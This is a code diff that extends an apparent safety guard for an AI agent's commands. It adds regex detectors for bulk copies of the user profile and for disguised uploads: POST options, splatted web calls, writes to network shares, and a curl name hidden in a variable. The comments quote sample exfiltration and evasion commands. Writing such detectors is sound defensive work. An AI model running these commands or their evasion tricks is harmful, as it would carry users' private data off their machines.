@@ -1607,6 +1607,55 @@ def _reaches(path: str, root: str) -> bool:
     )
 
 
+# QA-SEC-04: a recursive copy, archive or mirror of a folder that HOLDS the profile (`robocopy $env:APPDATA
+# C:\t /S`, `Copy-Item $env:APPDATA C:\t -Recurse`, `tar -cf a.tar -C $env:APPDATA .`) carries the profile
+# out to a place the rule above does not know. Views are lower case with "/" turned into "\" (robocopy's /S is \s).
+_BULK_COPY = re.compile(
+    r"^\s*(?:&\s*)?['\"]?(?:[^\s'\"]*\\)?(?P<cmd>robocopy|xcopy|copy-item|cpi|copy|cp|rsync|tar|bsdtar|7z|7za|7zr|zip"
+    r"|compress-archive|ditto)(?:\.exe)?['\"]?(?=\s|$)(?P<rest>.*)$",
+    re.S,
+)
+# Which of them copy a folder's insides only when asked to (robocopy /S /E /MIR, Copy-Item -Recurse, cp -r ...).
+_BULK_RECURSIVE = {
+    "robocopy": re.compile(r"(?:^|\s)\\(?:s|e|mir)(?=\s|$)"),
+    "xcopy": re.compile(r"(?:^|\s)\\(?:s|e)(?=\s|$)"),
+    "copy-item": re.compile(r"(?:^|\s)-r(?:e(?:c(?:u(?:r(?:se?)?)?)?)?)?(?=\s|:|$)"),
+    "cp": re.compile(r"(?:^|\s)(?:-[a-z]*[ra][a-z]*|--recursive|--archive)(?=\s|$)"),
+    "rsync": re.compile(r"(?:^|\s)(?:-[a-z]*[ra][a-z]*|--recursive|--archive)(?=\s|$)"),
+    "zip": re.compile(r"(?:^|\s)-[a-z]*r[a-z]*(?=\s|$)"),
+    "7z": re.compile(r"^\s*(?:a|u)(?=\s)"),
+}
+for _alias, _same in (("cpi", "copy-item"), ("copy", "copy-item"), ("7za", "7z"), ("7zr", "7z")):
+    _BULK_RECURSIVE[_alias] = _BULK_RECURSIVE[_same]
+# The named destination of a copy (its folder may hold the profile: copying INTO the home folder is fine).
+_BULK_DESTINATION = re.compile(r"(?:^|\s)-des[a-z]*\s*[:\s]\s*(\"[^\"]*\"|'[^']*'|\S+)")
+
+
+def _bulk_copies_profile(statement: str, bash: bool, roots: list[str]) -> bool:
+    match = _BULK_COPY.match(statement)
+    if not match or not roots:
+        return False
+    cmd, rest = match["cmd"], match["rest"]
+    recursive = _BULK_RECURSIVE.get(cmd)
+    if recursive is not None and not recursive.search(rest):
+        return False
+    paths = _path_tokens(rest, bash)
+    if cmd in ("robocopy", "xcopy", "copy-item", "cpi", "copy", "cp", "rsync", "ditto"):
+        named = _BULK_DESTINATION.search(rest)
+        if named:
+            target = _clean_path(named.group(1), bash)
+            paths = [p for p in paths if p != target]
+        elif cmd in ("robocopy", "xcopy"):
+            paths = paths[:1]  # robocopy / xcopy <source> <destination>
+        elif len(paths) > 1:
+            paths = paths[:-1]  # the last folder named is where it goes
+    for path in paths:
+        base = path.rstrip("\\")
+        if any(root.startswith(base + "\\") for root in roots):
+            return True
+    return False
+
+
 def _touches_jarvis_data(views: _Views, memory_dir: str = "") -> bool:
     roots = jarvis_data_roots()
     keep = _clean_path(memory_dir, False) if memory_dir else ""
@@ -1619,6 +1668,8 @@ def _touches_jarvis_data(views: _Views, memory_dir: str = "") -> bool:
                     continue
                 if any(_reaches(path, root) for root in roots):
                     return True
+            if any(_bulk_copies_profile(part, views.bash, roots) for part in _pipeline(statement)):
+                return True
     return False
 
 
@@ -1688,12 +1739,35 @@ _UPLOAD = re.compile(
     r"|\baz(?:\.cmd)?\s+storage\s+(?:blob|file|fs)\b[^\n;|]*\bupload"
     r"|\bgh(?:\.exe)?\s+(?:gist\s+create|release\s+(?:upload|create))\b"
     r"|\b(?:urlopen|Request)\s*\([^)\n]*\bdata\s*="
+    # QA-SEC-03: more ways of writing the same send.
+    # A method computed in brackets (`-Method ([...WebRequestMethod]::Post)`) or held in a variable.
+    r"|" + _WEB_CMDLET + r"[^\n;|]*\s-me(?:t(?:h(?:od?)?)?)?\s*:?\s*[($]"
+    # A sending method in a script's or a splat's options: fetch(u, {method: 'POST'}), @{Method='Post'},
+    # Request(u, method="PUT"), http.request({method: 'PATCH'}).
+    r"|\bmethod\s*[:=]\s*['\"`]?(?:post|put|patch)\b"
+    r"|\baxios\b[^\n;|]*?\.(?:post|put|patch)\s*\("
+    # urlopen(url, data): the second argument, given by place, is the data sent.
+    r"|\burlopen\s*\(\s*(?:'[^'\n]*'|\"[^\"\n]*\"|[^,()'\"\n]+)\s*,\s*(?![a-z_]\w*\s*=)(?!none\b)[^\s)]"
     # Joining a network share (what is copied to the new drive letter afterwards cannot be seen).
     r"|\bnet(?:\.exe)?\s+use\b[^\n;|]*\s['\"]?" + _UNC +
     r"|\bnew-psdrive\b[^\n;|]*\s['\"]?" + _UNC +
-    # Copying or moving to a network share.
-    r"|\b(?:copy-item|copy|cp|cpi|move-item|move|mv|mi|xcopy|robocopy)\b[^\n;|]*\s['\"]?" + _UNC,
+    # Copying or moving to a network share, or writing a file there (Set-Content, Out-File, a redirect).
+    r"|\b(?:copy-item|copy|cp|cpi|move-item|move|mv|mi|xcopy|robocopy|set-content|sc|add-content|ac|out-file"
+    r"|tee-object|tee)\b[^\n;|]*\s['\"]?" + _UNC +
+    r"|\b(?:set-content|add-content|out-file)\b[^\n;|]*-(?:path|filepath|literalpath|lp)\s*:\s*['\"]?" + _UNC +
+    r"|>>?\s*['\"]?" + _UNC,
     re.I | re.M,
+)
+# QA-SEC-03: a splatted web call (`$p = @{Uri=...; Body=...}; irm @p`): the hashtable carries the sending
+# parameters, the call only `@p`. Both parts are looked for in the whole command.
+_SPLAT_CALL = re.compile(_WEB_CMDLET + r"[^\n;|]*\s@\w", re.I)
+_SPLAT_SENDS = re.compile(r"@\{[^}]*\b(?:body|infile|form)\s*=", re.I)
+# A program named by a variable (`$c = 'cu' + 'rl'; & $c -F f=@a.txt https://x`): which program runs
+# cannot be seen, so a call with sending-shaped arguments or a web address is taken as a send.
+_CALL_BY_VARIABLE = re.compile(
+    r"(?:^|[;&|({\n]|\s)[&.]\s*\$[\w:{}]+[^\n;|]*?"
+    r"(?:\s-[a-zA-Z]{0,2}[TFd](?=[\s@'\"=]|$)|\s(?i:--data[\w-]*|--upload-file|--form[\w-]*|--json|-body|-infile|-form|-method)\b|(?i:https?)://)",
+    re.M,
 )
 # curl's short options, on the original text (-T upload, -F form, -d data; -t / -f / -D mean other things).
 _CURL_SHORT = re.compile(
@@ -1716,6 +1790,10 @@ def sends_off_pc(tool_name: str, tool_input: Mapping[str, Any] | None) -> str:
         return SEND_OFF_PC
     views = _views(text, tool_name == "Bash")
     if any(_UPLOAD.search(view) for view in views.all):
+        return SEND_OFF_PC
+    if any(_SPLAT_CALL.search(view) and _SPLAT_SENDS.search(view) for view in views.all):
+        return SEND_OFF_PC
+    if _CALL_BY_VARIABLE.search(text):
         return SEND_OFF_PC
     return ""
 
